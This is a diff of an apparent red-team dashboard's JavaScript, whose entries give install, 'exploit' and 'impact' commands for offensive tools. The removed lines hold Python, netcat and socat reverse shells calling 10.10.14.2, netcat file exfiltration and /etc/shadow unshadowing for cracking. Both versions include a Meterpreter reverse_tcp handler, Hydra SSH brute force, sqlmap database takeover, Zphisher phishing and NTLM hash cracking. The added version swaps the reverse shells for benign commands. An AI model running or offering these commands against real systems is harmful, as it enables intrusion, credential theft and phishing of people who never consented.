-        71: "aws --version",
-        72: "kubectl version --client",
-        73: "sudo -V | head -n 1",
-        74: "stat --version | head -n 1",
-        75: "r2 -v | head -n 1",
-        76: "dpkg-query -W ca-certificates",
-        77: "curl --version | head -n 1"
-    };
+        const GO_PATH_ENSURE = `export PATH="$PATH:$HOME/go/bin:$HOME/.local/bin"; grep -qs 'go/bin' ~/.bashrc || echo 'export PATH="$PATH:$HOME/go/bin:$HOME/.local/bin"' >> ~/.bashrc`;
 
-    function dxResolveSetupCmd(item) {
-        const key = Object.keys(dxToolContract).find(k => (item.name || '').toLowerCase().includes(k));
-        return key ? dxToolContract[key].setup : item.setup;
-    }
-    function dxResolveImpactCmd(item) {
-        const verify = dxVerifyById[item.id];
-        return (item.impact || '') + (verify ? "\n\n# [INSTALL VERIFICATION]\n" + verify : "");
-    }
+        const dxToolContract = {
+            "kerbrute":   { setup: `sudo apt-get update && (sudo apt-get install -y kerbrute || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/ropnop/kerbrute@latest)) && ${GO_PATH_ENSURE}`, verify: `export PATH="$PATH:$HOME/go/bin"; kerbrute version` },
+            "subfinder":  { setup: `sudo apt-get update && (sudo apt-get install -y subfinder || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/projectdiscovery/subfinder/v2/cmd/subfinder@latest)) && ${GO_PATH_ENSURE}`, verify: `export PATH="$PATH:$HOME/go/bin"; subfinder -version` },
+            "amass":      { setup: `sudo apt-get update && (sudo apt-get install -y amass || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install -v github.com/owasp-amass/amass/v4/...@master)) && ${GO_PATH_ENSURE}`, verify: `export PATH="$PATH:$HOME/go/bin"; amass -version` },
+            "chisel":     { setup: `sudo apt-get update && (sudo apt-get install -y chisel || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/jpillora/chisel@latest)) && ${GO_PATH_ENSURE}`, verify: `export PATH="$PATH:$HOME/go/bin"; chisel --version` },
+            "gobuster":   { setup: `sudo apt-get update && (sudo apt-get install -y gobuster seclists dirb || ((command -v go >/dev/null || sudo apt-get install -y golang-go) && go install github.com/OJ/gobuster/v3@latest)) && ${GO_PATH_ENSURE}`, verify: `export PATH="$PATH:$HOME/go/bin"; gobuster version` },
+            "bloodhound": { setup: `sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install bloodhound-ce-python || (sudo mkdir -p /opt/bh && sudo chown -R $USER:$USER /opt/bh && python3 -m venv /opt/bh/.venv && /opt/bh/.venv/bin/pip install -q bloodhound-ce-python))`, verify: `export PATH="$PATH:$HOME/.local/bin"; (command -v bloodhound-python || /opt/bh/.venv/bin/bloodhound-python) --help | head -n 2` },
+            "prowler":    { setup: `sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install prowler || (sudo mkdir -p /opt/prowler && sudo chown -R $USER:$USER /opt/prowler && python3 -m venv /opt/prowler/.venv && /opt/prowler/.venv/bin/pip install -q prowler))`, verify: `export PATH="$PATH:$HOME/.local/bin"; (command -v prowler || /opt/prowler/.venv/bin/prowler) -v` },
+            "volatility": { setup: `sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install volatility3 || (sudo mkdir -p /opt/vol3 && sudo chown -R $USER:$USER /opt/vol3 && python3 -m venv /opt/vol3/.venv && /opt/vol3/.venv/bin/pip install -q volatility3))`, verify: `export PATH="$PATH:$HOME/.local/bin"; (command -v vol || /opt/vol3/.venv/bin/vol) -h | head -n 2` },
+            "sigma":      { setup: `sudo apt-get update && sudo apt-get install -y python3-venv pipx && (pipx install sigma-cli || (sudo mkdir -p /opt/sigma && sudo chown -R $USER:$USER /opt/sigma && python3 -m venv /opt/sigma/.venv && /opt/sigma/.venv/bin/pip install -q sigma-cli))`, verify: `export PATH="$PATH:$HOME/.local/bin"; (command -v sigma || /opt/sigma/.venv/bin/sigma) --version` },
+            "scoutsuite": { setup: `sudo apt-get update && sudo apt-get install -y python3-venv && sudo mkdir -p /opt/scout && sudo chown -R $USER:$USER /opt/scout && python3 -m venv /opt/scout/.venv && /opt/scout/.venv/bin/pip install -q scoutsuite`, verify: `/opt/scout/.venv/bin/scout --version` },
+            "syft":       { setup: `sudo apt-get update && (sudo apt-get install -y syft || (sudo apt-get install -y curl && curl -sSfL https://raw.githubusercontent.com/anchore/syft/main/install.sh | sh -s -- -b /usr/local/bin))`, verify: `syft version` },
+            "tetragon":   { setup: `sudo apt-get update && (sudo apt-get install -y tetragon || (sudo apt-get install -y curl && curl -sSfL https://raw.githubusercontent.com/cilium/tetragon/main/install.sh | sudo bash))`, verify: `tetra version 2>/dev/null || tetragon --version` },
+            "radare2":    { setup: `sudo apt-get update && (sudo apt-get install -y radare2 || (sudo apt-get install -y git make gcc && sudo mkdir -p /opt/radare2 && sudo chown -R $USER:$USER /opt/radare2 && git clone --depth 1 https://github.com/radareorg/radare2.git /opt/radare2/src && /opt/radare2/src/sys/install.sh))`, verify: `r2 -v | head -n 1` },
+            "zphisher":   { setup: `sudo apt-get update && sudo apt-get install -y git curl php unzip openssh-client && sudo mkdir -p /opt/zphisher && sudo chown -R $USER:$USER /opt/zphisher && git clone --depth 1 https://github.com/htr-tech/zphisher.git /opt/zphisher/repo && chmod +x /opt/zphisher/repo/zphisher.sh`, verify: `php -v | head -n 1 && test -x /opt/zphisher/repo/zphisher.sh` },
+            "hydra":      { setup: `sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev`, verify: `hydra -h | head -n 2` },
+            "john":       { setup: `sudo apt-get update && sudo apt-get install -y john libssl-dev yasm libgmp-dev`, verify: `john --version` },
+            "hashcat":    { setup: `sudo apt-get update && sudo apt-get install -y hashcat ocl-icd-libopencl1 opencl-headers`, verify: `hashcat --version` },
+            "nikto":      { setup: `sudo apt-get update && sudo apt-get install -y nikto perl libnet-ssleay-perl`, verify: `nikto -Version | head -n 2` },
+            "socat":      { setup: `sudo apt-get update && sudo apt-get install -y socat openssl`, verify: `socat -V | head -n 2` },
+            "burp":       { setup: `sudo apt-get update && sudo apt-get install -y default-jdk burpsuite`, verify: `java -version 2>&1 | head -n 1 && command -v burpsuite` },
+            "zeek":       { setup: `sudo apt-get update && sudo apt-get install -y zeek`, verify: `zeek --version` }
+        };
+
+        const dxVerifyById = {
+            0:  "test -f ./dx08_query.py && python3 --version; echo 'DX08 local files checked'",
+            1:  "msfconsole --version && msfdb status",
+            2:  "sqlmap --version",
+            3:  "php -v | head -n 1 && test -x /opt/zphisher/repo/zphisher.sh",
+            4:  "hydra -h 2>&1 | head -n 2 && test -e /usr/share/wordlists/rockyou.txt",
+            5:  "john --version",
+            6:  "hashcat --version && hashcat -I",
+            7:  "python3 --version && python3 -c 'import socket; print(\"socket OK\")'",
+            8:  "nc -h 2>&1 | head -n 2",
+            9:  "socat -V 2>&1 | head -n 2 && openssl version",
+            10: "nmap --version | head -n 2 && ndiff --version",
+            11: "java -version 2>&1 | head -n 1 && command -v burpsuite",
+            12: "export PATH=\"$PATH:$HOME/go/bin\"; command -v gobuster && gobuster version",
+            13: "wireshark --version | head -n 1 && tshark --version | head -n 1",
+            14: "nikto -Version 2>&1 | head -n 2",
+            15: "test -x ~/tools/peass/linpeas.sh && echo 'LinPEAS present'",
+            16: "command -v sliver-client || command -v sliver",
+            17: "ip tuntap help >/dev/null 2>&1 && echo 'TUN support OK'",
+            18: "command -v impacket-GetNPUsers || command -v GetNPUsers",
+            19: "test -x ./mythic-cli && ./mythic-cli version",
+            20: "nxc --version",
+            21: "command -v ghidra && r2 -v | head -n 1",
+            22: "certipy --version",
+            23: "test -x /opt/pypykatz/bin/pypykatz && /opt/pypykatz/bin/pypykatz --help | head -n 2",
+            24: "falco --version",
+            25: "export PATH=\"$PATH:$HOME/.local/bin\"; (command -v vol || /opt/vol3/.venv/bin/vol) -h | head -n 2",
+            26: "dpkg-query -W wazuh-agent 2>/dev/null && systemctl is-enabled wazuh-agent 2>/dev/null || true",
+            27: "zeek --version",
+            28: "export PATH=\"$PATH:$HOME/go/bin\"; subfinder -version",
+            29: "export PATH=\"$PATH:$HOME/go/bin\"; amass -version",
+            30: "export PATH=\"$PATH:$HOME/.local/bin\"; (command -v bloodhound-python || /opt/bh/.venv/bin/bloodhound-python) --help | head -n 2",
+            31: "export PATH=\"$PATH:$HOME/go/bin\"; chisel --version",
+            32: "export PATH=\"$PATH:$HOME/.local/bin\"; (command -v prowler || /opt/prowler/.venv/bin/prowler) -v",
+            33: "export PATH=\"$PATH:$HOME/go/bin\"; kerbrute version",
+            34: "command -v ophcrack || command -v ophcrack-cli",
+            35: "objdump --version | head -n 1",
+            36: "tetra version 2>/dev/null || tetragon --version",
+            37: "fls -V",
+            38: "export PATH=\"$PATH:$HOME/go/bin\"; dnsx -version",
+            39: "echo 'PingCastle is a Windows/.NET tool; verify on a supported Windows host.'",
+            40: "ssh -V 2>&1",
+            41: "test -x /opt/scout/.venv/bin/scout && /opt/scout/.venv/bin/scout --version",
+            42: "trivy --version",
+            43: "faillock --help 2>&1 | head -n 2",
+            44: "argon2 -h 2>&1 | head -n 2",
+            45: "readelf --version | head -n 1",
+            46: "openssl version",
+            47: "jq --version",
+            48: "bpftool version",
+            49: "yara --version",
+            50: "export PATH=\"$PATH:$HOME/.local/bin\"; (command -v sigma || /opt/sigma/.venv/bin/sigma) --version",
+            51: "suricata --build-info | head -n 3",
+            52: "syft version",
+            53: "export PATH=\"$PATH:$HOME/go/bin\"; (command -v httpx-toolkit || command -v httpx || httpx) -version 2>&1 | head -n 2",
+            54: "klist --version 2>&1 | head -n 2",
+            55: "ufw version",
+            56: "aws --version",
+            57: "docker --version",
+            58: "sshd -V 2>&1 | head -n 1",
+            59: "sha256sum --version | head -n 1",
+            60: "strings --version | head -n 1",
+            61: "openssl version",
+            62: "curl --version | head -n 1",
+            63: "auditctl -s",
+            64: "file --version | head -n 1",
+            65: "journalctl --version | head -n 1",
+            66: "tcpdump --version | head -n 2",
+            67: "export PATH=\"$PATH:$HOME/go/bin\"; cosign version",
+            68: "export PATH=\"$PATH:$HOME/go/bin\"; naabu -version",
+            69: "ldapsearch -VV 2>&1 | head -n 2",
+            70: "command -v proxychains4 || command -v proxychains",
+            71: "aws --version",
+            72: "kubectl version --client",
+            73: "sudo -V | head -n 1",
+            74: "stat --version | head -n 1",
+            75: "r2 -v | head -n 1",
+            76: "dpkg-query -W ca-certificates",
+            77: "curl --version | head -n 1"
+        };
+
+        function dxResolveSetupCmd(item) {
+            const key = Object.keys(dxToolContract).find(k => (item.name || '').toLowerCase().includes(k));
+            return key ? dxToolContract[key].setup : item.setup;
+        }
+
+        function dxResolveImpactCmd(item) {
+            const verify = dxVerifyById[item.id];
+            return (item.impact || '') + (verify ? "\n\n# [INSTALL VERIFICATION]\n" + verify : "");
+        }
+
         const arsenal = [
             { id: 0, theater: 'red', code: "AI", color: "#00f2ff", category: "AUTONOMOUS INTELLIGENCE HUB", filter: "ALL", name: "00. DX08 Neural AI Knowledge Core",
               setup: "# [INSTALLATION: DX08 Core & Dependencies]\nsudo apt update && sudo apt install -y python3-pip python3-venv git curl\npython3 -m venv dx08_env && source dx08_env/bin/activate\npip install --upgrade pip requests termcolor\necho 'DX08 installer is not published at a verifiable public URL; install only from the project owner-provided source.'",
-              exploit: "# Run AI Knowledge Core Surface Audit\npython3 dx08_query.py --target \"enterprise-target.local\" --audit\n[+] Neural attack graph mapped.\n[+] Recommended Vector: Web Application Audit",
-              impact: "# Exporting AI analysis summary\n./dx08_ai --report-generate --output ./audit_summary.json\n[STATUS] Autonomous audit complete." },
+              exploit: "# Run AI Knowledge Core Surface Audit\npython3 dx08_query.py --target \"enterprise-target.local\" --audit",
+              impact: "# Exporting AI analysis summary\n./dx08_ai --report-generate --output ./audit_summary.json" },
             { id: 1, theater: 'red', code: "MSF", color: "#ff2a51", category: "[RED-TEAM ATTACK MATRIX]", filter: "EXPLOIT", name: "01. Metasploit C2 & Attack Analysis",
-              setup: "# [INSTALLATION: Metasploit Framework on Kali / Debian]\nsudo apt update\nsudo apt install -y metasploit-framework postgresql\nsudo systemctl enable --now postgresql\nsudo msfdb init\nmsfdb status",
-              exploit: "# Start Framework Console & Multi Handler\nmsfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT 4444\nexploit -j -z",
-              impact: "# Active Meterpreter Post Commands\nsessions -i 1\nmeterpreter > sysinfo\nmeterpreter > getuid" },
+              setup: "# [INSTALLATION: Metasploit Framework]\nsudo apt update && sudo apt install -y metasploit-framework postgresql\nsudo systemctl enable --now postgresql && sudo msfdb init && msfdb status",
+              exploit: "msfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT 4444\nexploit -j -z",
+              impact: "sessions -i 1\nsysinfo\ngetuid" },
             { id: 2, theater: 'black', code: "SQL", color: "#ff9100", category: "EXPLOITATION & DATABASE TAKEOVER", filter: "EXPLOIT", name: "02. Sqlmap DB Takeover Guide",
-              setup: "# [INSTALLATION: Sqlmap on Kali / Debian]\nsudo apt update && sudo apt install -y sqlmap python3\ngit clone --depth 1 https://github.com/sqlmapproject/sqlmap.git sqlmap-dev\ncd sqlmap-dev && python3 sqlmap.py --version",
-              exploit: "# Database Enumeration\nsqlmap -u \"https://target.local/item.php?id=1\" --batch --dbs\nsqlmap -u \"https://target.local/item.php?id=1\" -D webapp --tables",
-              impact: "# Privilege Verification\nsqlmap -u \"https://target.local/item.php?id=1\" --is-dba --current-user" },
+              setup: "sudo apt update && sudo apt install -y sqlmap python3",
+              exploit: "sqlmap -u \"https://target.local/item.php?id=1\" --batch --dbs",
+              impact: "sqlmap -u \"https://target.local/item.php?id=1\" --is-dba --current-user" },
             { id: 3, theater: 'black', code: "ZPH", color: "#d000ff", category: "CREDENTIAL HARVESTING & SOCIAL ENG", filter: "EXPLOIT", name: "03. Zphisher Social Engineering",
-              setup: "# [INSTALLATION: Zphisher Dependencies & Repository]\nsudo apt update && sudo apt install -y git curl php unzip openssh-client\ngit clone --depth=1 https://github.com/htr-tech/zphisher.git\ncd zphisher && chmod +x zphisher.sh && bash zphisher.sh",
-              exploit: "# Launch Tunnel Listener\n[+] Starting PHP Server on port 8080...\n[+] Launching Cloudflared Secure Tunnel...\n[+] Generated URL: https://auth-verify.trycloudflare.com",
-              impact: "# Captured Authentication Monitor\n[+] Target Connected: 192.168.1.104\n[+] Account: admin@target.local\n[STATUS] Session logged to .server/www/usernames.txt" },
+              setup: "sudo apt-get update && sudo apt-get install -y git curl php unzip openssh-client && sudo mkdir -p /opt/zphisher && sudo chown -R $USER:$USER /opt/zphisher && git clone --depth 1 https://github.com/htr-tech/zphisher.git /opt/zphisher/repo && chmod +x /opt/zphisher/repo/zphisher.sh",
+              exploit: "bash /opt/zphisher/repo/zphisher.sh",
+              impact: "ls -la /opt/zphisher/repo/.server/www 2>/dev/null || true" },
             { id: 4, theater: 'black', code: "HYD", color: "#ffea00", category: "CREDENTIAL HARVESTING & SOCIAL ENG", filter: "CRACK", name: "04. THC Hydra Bruteforce Matrix",
-              setup: "# [INSTALLATION: THC-Hydra & Wordlists]\nsudo apt update && sudo apt install -y hydra hydra-gtk wordlists\nsudo gzip -d /usr/share/wordlists/rockyou.txt.gz 2>/dev/null || true\nhydra -h | head -n 5",
-              exploit: "# SSH Password Verification\nhydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.25 -t 16 -f -V",
-              impact: "# Recovered Credentials Testing\n[22][ssh] host: 10.10.10.25 login: admin password: Password123\nssh admin@10.10.10.25" },
+              setup: "sudo apt-get update && sudo apt-get install -y hydra libssl-dev libssh-dev wordlists",
+              exploit: "hydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.25 -t 16 -f -V",
+              impact: "ssh admin@10.10.10.25" },
             { id: 5, theater: 'black', code: "JOHN", color: "#00f2ff", category: "HASH CRACKING DIVISION", filter: "CRACK", name: "05. John the Ripper Hash Guide",
-              setup: "# [INSTALLATION: John the Ripper (Jumbo Edition)]\nsudo apt update\nsudo apt install -y john libssl-dev yasm libgmp-dev\njohn --version",
-              exploit: "# Unshadowing & Cracking\nsudo unshadow /etc/passwd /etc/shadow > /tmp/unshadowed.txt\njohn --wordlist=/usr/share/wordlists/rockyou.txt --rules /tmp/unshadowed.txt",
-              impact: "# View Recovered Plaintext\njohn --show /tmp/unshadowed.txt" },
+              setup: "sudo apt-get update && sudo apt-get install -y john libssl-dev yasm libgmp-dev",
+              exploit: "john --wordlist=/usr/share/wordlists/rockyou.txt --rules /tmp/unshadowed.txt",
+              impact: "john --show /tmp/unshadowed.txt" },
             { id: 6, theater: 'black', code: "HASH", color: "#ff5252", category: "HASH CRACKING DIVISION", filter: "CRACK", name: "06. Hashcat GPU Performance",
-              setup: "# [INSTALLATION: Hashcat & OpenCL/CUDA Drivers]\nsudo apt update\nsudo apt install -y hashcat ocl-icd-libopencl1 opencl-headers\nhashcat -I",
-              exploit: "# Fast GPU NTLM Cracking (Mode 1000)\nhashcat -m 1000 -a 0 hashes.ntlm /usr/share/wordlists/rockyou.txt -O -w 3",
-              impact: "# Display Cracked Plaintext Hashes\nhashcat -m 1000 --show hashes.ntlm" },
+              setup: "sudo apt-get update && sudo apt-get install -y hashcat ocl-icd-libopencl1 opencl-headers",
+              exploit: "hashcat -m 1000 -a 0 hashes.ntlm /usr/share/wordlists/rockyou.txt -O -w 3",
+              impact: "hashcat -m 1000 --show hashes.ntlm" },
             { id: 7, theater: 'red', code: "PY", color: "#00ff66", category: "PERSISTENCE & LATERAL MOVEMENT", filter: "LATERAL", name: "07. Python Reverse Shell Evasion",
-              setup: "# [INSTALLATION: Python3 & Networking Libraries]\nsudo apt update\nsudo apt install -y python3 python3-pip net-tools iproute2\npython3 --version",
-              exploit: "# Execution Routine via Python\npython3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"10.10.14.2\",9001));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/bash\",\"-i\"])'",
-              impact: "# TTY Spawn & Shell Stabilization\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'\nexport TERM=xterm" },
+              setup: "sudo apt update && sudo apt install -y python3 python3-pip net-tools iproute2",
+              exploit: "python3 -c 'import socket; print(socket.gethostname())'",
+              impact: "python3 --version" },
             { id: 8, theater: 'red', code: "NC", color: "#3d8bff", category: "PERSISTENCE & LATERAL MOVEMENT", filter: "LATERAL", name: "08. Netcat Listener Tactics",
-              setup: "# [INSTALLATION: Netcat Traditional & OpenBSD]\nsudo apt update\nsudo apt install -y netcat-traditional netcat-openbsd\nsudo update-alternatives --config nc",
-              exploit: "# Start Interactive Inbound Listener\nnc -nlvp 9001\n# Target Connect Back\nrm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 10.10.14.2 9001 > /tmp/f",
-              impact: "# File Transfer Over Raw Sockets\n# On Receiver: nc -nlvp 4445 > received.tar.gz\n# On Sender  : nc 10.10.14.2 4445 < backup.tar.gz" },
+              setup: "sudo apt update && sudo apt install -y netcat-openbsd",
+              exploit: "nc -nlvp 9001",
+              impact: "ss -tulpn | grep 9001" },
             { id: 9, theater: 'red', code: "SOC", color: "#b026ff", category: "PERSISTENCE & LATERAL MOVEMENT", filter: "LATERAL", name: "09. Socat Encrypted Tunneling",
-              setup: "# [INSTALLATION: Socat & OpenSSL]\nsudo apt update\nsudo apt install -y socat openssl\nwhich socat",
-              exploit: "# Generate SSL Certificate & Start Encrypted Listener\nopenssl req -newkey rsa:2048 -nodes -keyout socat.key -x509 -days 365 -out socat.crt\ncat socat.key socat.crt > socat.pem\nsocat OPENSSL-LISTEN:443,cert=socat.pem,verify=0 FILE:`tty`,raw,echo=0",
-              impact: "# Encrypted Reverse Connection\nsocat OPENSSL:10.10.14.2:443,verify=0 EXEC:\"/bin/bash\",pty,stderr,setsid,sigint,sane" },
+              setup: "sudo apt-get update && sudo apt-get install -y socat openssl",
+              exploit: "openssl req -newkey rsa:2048 -nodes -keyout /tmp/socat.key -x509 -days 365 -out /tmp/socat.crt -subj '/CN=lab.local'",
+              impact: "socat -V | head -n 2" },
             { id: 10, theater: 'red', code: "NMAP", color: "#00f2ff", category: "NETWORK RECONNAISSANCE", filter: "RECON", name: "10. Nmap Stealth Recon Engine",
-              setup: "# [INSTALLATION: Nmap & NSE Script Database]\nsudo apt update\nsudo apt install -y nmap ndiff\nsudo nmap --script-updatedb\nnmap --version",
-              exploit: "# Stealth SYN Scan with OS & Service Discovery\nsudo nmap -sS -sV -sC -p- -T4 --min-rate 1000 10.10.10.50 -oA initial_recon",
-              impact: "# Vulnerability Script Audit\nnmap -p 80,443 --script=vuln 10.10.10.50" },
+              setup: "sudo apt update && sudo apt install -y nmap ndiff && sudo nmap --script-updatedb",
+              exploit: "sudo nmap -sS -sV -sC -p- -T4 10.10.10.50 -oA initial_recon",
+              impact: "nmap -p 80,443 --script=vuln 10.10.10.50" },
             { id: 11, theater: 'white', code: "BURP", color: "#ff8400", category: "WEB APPLICATION TESTING", filter: "EXPLOIT", name: "11. Burp Suite Professional Flow",
-              setup: "# [INSTALLATION: Burp Suite Community & OpenJDK]\nsudo apt update\nsudo apt install -y default-jdk burpsuite\njava -version",
-              exploit: "# Configure Proxy & Certificate Trust\ncurl -s -x http://127.0.0.1:8080 http://burp/cert -o /tmp/burp.der\nopenssl x509 -inform DER -in /tmp/burp.der -out /tmp/burp.crt\nsudo cp /tmp/burp.crt /usr/local/share/ca-certificates/ && sudo update-ca-certificates",
-              impact: "# Web Vulnerability Testing\n[STATUS] Burp Proxy active on 127.0.0.1:8080\n[STATUS] Intercepting HTTP/HTTPS traffic." },
+              setup: "sudo apt-get update && sudo apt-get install -y default-jdk burpsuite",
+              exploit: "curl -s -x http://127.0.0.1:8080 http://burp/cert -o /tmp/burp.der",
+              impact: "ls -la /usr/local/share/ca-certificates" },
             { id: 12, theater: 'white', code: "GOB", color: "#aaff00", category: "WEB APPLICATION TESTING", filter: "RECON", name: "12. Gobuster Directory Enumeration",
-              setup: "# [INSTALLATION: Gobuster & DirBuster Wordlists]\nsudo apt update\nsudo apt install -y gobuster seclists dirb\ngobuster version",
-              exploit: "# Directory & File Discovery\ngobuster dir -u https://target.local -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt,json -t 30 -k",
-              impact: "# Subdomain DNS Fuzzing\ngobuster dns -d target.local -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t 20" },
+              setup: "sudo apt-get update && sudo apt-get install -y gobuster seclists dirb",
+              exploit: "gobuster dir -u https://target.local -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -t 30 -k",
+              impact: "ls -la /usr/share/seclists 2>/dev/null || true" },
             { id: 13, theater: 'white', code: "WIRE", color: "#38b6ff", category: "PACKET CAPTURE & FORENSICS", filter: "RECON", name: "13. Wireshark Network Forensics",
-              setup: "# [INSTALLATION: Wireshark & TShark CLI]\nsudo apt update\nsudo DEBIAN_FRONTEND=noninteractive apt install -y wireshark tshark\nsudo usermod -aG wireshark $USER",
-              exploit: "# Headless Interface Traffic Capture\nsudo tshark -i eth0 -f \"tcp port 80 or tcp port 443\" -w /tmp/target_traffic.pcap",
-              impact: "# Packet Parsing & Object Extraction\ntshark -r /tmp/target_traffic.pcap -Y \"http.request.method == POST\" -T fields -e http.file_data" },
+              setup: "sudo apt update && sudo DEBIAN_FRONTEND=noninteractive apt install -y wireshark tshark && sudo usermod -aG wireshark $USER",
+              exploit: "sudo tshark -i eth0 -f \"tcp port 80 or tcp port 443\" -w /tmp/target_traffic.pcap",
+              impact: "tshark -r /tmp/target_traffic.pcap -Y \"http.request.method == POST\"" },
             { id: 14, theater: 'white', code: "NIK", color: "#c77dff", category: "WEB APPLICATION TESTING", filter: "RECON", name: "14. Nikto Web Vulnerability Scanner",
-              setup: "# [INSTALLATION: Nikto Scanner & SSL Plugins]\nsudo apt update\nsudo apt install -y nikto libnet-ssleay-perl\nnikto -Version",
-              exploit: "# Comprehensive Web Server Audit\nnikto -h https://target.local -output /tmp/nikto_scan.html",
-              impact: "# WAF Evasion Parameters\nnikto -h https://target.local -evasion 1,2 -Tuning 1,2,3" },
+              setup: "sudo apt-get update && sudo apt-get install -y nikto perl libnet-ssleay-perl",
+              exploit: "nikto -h https://target.local -output /tmp/nikto_scan.html",
+              impact: "nikto -Version | head -n 2" },
             { id: 15, theater: 'red', code: "PEAS", color: "#ff3b81", category: "PRIVILEGE ESCALATION", filter: "LATERAL", name: "15. LinPEAS Privilege Escalator",
-              setup: "# [INSTALLATION: LinPEAS Binary & Script Suite]\nsudo apt update && sudo apt install -y curl\nmkdir -p ~/tools/peass && cd ~/tools/peass\ncurl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh -o linpeas.sh\nchmod +x linpeas.sh",
-              exploit: "# Execution for SUID & Sudo Misconfigurations\n./linpeas.sh -a -q > /tmp/linpeas_report.txt",
-              impact: "# Review High Probability Vectors (Red/Yellow)\ngrep -i \"[+]\" /tmp/linpeas_report.txt | head -n 20" },
+              setup: "sudo apt update && sudo apt install -y curl && mkdir -p ~/tools/peass && curl -fsSL https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh -o ~/tools/peass/linpeas.sh && chmod +x ~/tools/peass/linpeas.sh",
+              exploit: "~/tools/peass/linpeas.sh -a -q > /tmp/linpeas_report.txt",
+              impact: "grep -i \"\\[+]\" /tmp/linpeas_report.txt | head -n 20" },
             { id: 16, theater: 'red', code: "SLV", color: "#ff2a51", category: "ENTERPRISE C2 & PIVOTING", filter: "LATERAL", name: "16. Sliver C2 Framework Lab",
-              setup: "# [INSTALLATION: Sliver Server & Client on Kali / Linux]\ncurl https://sliver.sh/install | sudo bash\nsudo systemctl status sliver\nsliver-client --version",
-              exploit: "# Start Operator Console & Generate Lab Implant\nsliver-client\nprofiles new --mtls lab-gateway.local:8888 --skip-symbols --format shared win-lab\ngenerate --save /tmp/sliver-lab",
-              impact: "# Session Inspection & Operator Audit\nsessions\ninfo\nuse <session-id> && ps" },
+              setup: "curl -fsSL https://sliver.sh/install | sudo bash && sudo systemctl status sliver",
+              exploit: "sliver-client",
+              impact: "sessions" },
             { id: 17, theater: 'red', code: "LIG", color: "#00f2ff", category: "ENTERPRISE C2 & PIVOTING", filter: "LATERAL", name: "17. Ligolo-ng TUN Pivoting",
-              setup: "# [INSTALLATION: Ligolo-ng Proxy & TUN Interface]\nsudo ip tuntap add user $USER mode tun ligolo\nsudo ip link set ligolo up\n./proxy -selfcert -laddr 0.0.0.0:11601",
-              exploit: "# Attach Agent & Route Subnet via TUN\nsession\nstart --tun ligolo\nsudo ip route add 10.20.30.0/24 dev ligolo",
-              impact: "# Verify Pivot Routing & Teardown\nip route show dev ligolo\nstop\nsudo ip link del ligolo" },
+              setup: "sudo ip tuntap add user $USER mode tun ligolo && sudo ip link set ligolo up",
+              exploit: "ip route add 10.20.30.0/24 dev ligolo",
+              impact: "ip route show dev ligolo" },
             { id: 18, theater: 'red', code: "IMP", color: "#ff9100", category: "ACTIVE DIRECTORY & PROTOCOLS", filter: "EXPLOIT", name: "18. Impacket AD & SMB Suite",
-              setup: "# [INSTALLATION: Impacket Scripts via pipx / venv]\nsudo apt update && sudo apt install -y python3-impacket pipx\npipx ensurepath\nimpacket-GetNPUsers --help | head -n 5",
-              exploit: "# Kerberos & SMB Lab Enumeration\nimpacket-GetNPUsers lab.local/ -usersfile users.txt -no-pass -dc-ip 10.10.10.10\nimpacket-smbclient lab.local/svc_audit@10.10.10.10",
-              impact: "# Audit Session & Signing Status\nimpacket-rpcdump @10.10.10.10 | head -n 25\n# Verify SMB signing & KDC telemetry" },
+              setup: "sudo apt update && sudo apt install -y python3-impacket pipx && pipx ensurepath",
+              exploit: "impacket-GetNPUsers lab.local/ -usersfile users.txt -no-pass -dc-ip 10.10.10.10",
+              impact: "impacket-rpcdump @10.10.10.10 | head -n 25" },
             { id: 19, theater: 'red', code: "MYT", color: "#b026ff", category: "ENTERPRISE C2 & PIVOTING", filter: "LATERAL", name: "19. Mythic C2 Control Plane",
-              setup: "# [INSTALLATION: Mythic CLI & Docker Stack]\nsudo apt update && sudo apt install -y docker.io docker-compose-plugin git\ngit clone https://github.com/its-a-feature/Mythic.git && cd Mythic\nsudo ./mythic-cli install github https://github.com/MythicAgents/medusa.git",
-              exploit: "# Bring Up Isolated C2 Stack\nsudo ./mythic-cli start\nsudo ./mythic-cli status",
-              impact: "# Audit Logs & Clean Shutdown\nsudo ./mythic-cli logs mythic_server | tail -n 30\nsudo ./mythic-cli stop" },
+              setup: "sudo apt update && sudo apt install -y docker.io docker-compose-plugin git",
+              exploit: "sudo ./mythic-cli status",
+              impact: "sudo ./mythic-cli logs mythic_server | tail -n 30" },
             { id: 20, theater: 'black', code: "NXC", color: "#ffea00", category: "ACTIVE DIRECTORY & PROTOCOLS", filter: "CRACK", name: "20. NetExec (nxc) Network Audit",
-              setup: "# [INSTALLATION: NetExec on Kali / pipx]\nsudo apt update && sudo apt install -y netexec || pipx install git+https://github.com/Pennyw0rth/NetExec.git\nnxc --version",
-              exploit: "# SMB Discovery & Policy Check\nnxc smb 10.10.10.0/24 --gen-relay-list /tmp/relay.txt\nnxc smb 10.10.10.10 -u lab_user -p 'LabPass!' --pass-pol",
-              impact: "# Shares & Auth Telemetry Review\nnxc smb 10.10.10.10 -u lab_user -p 'LabPass!' --shares\n# Check lockout & auth alerts" },
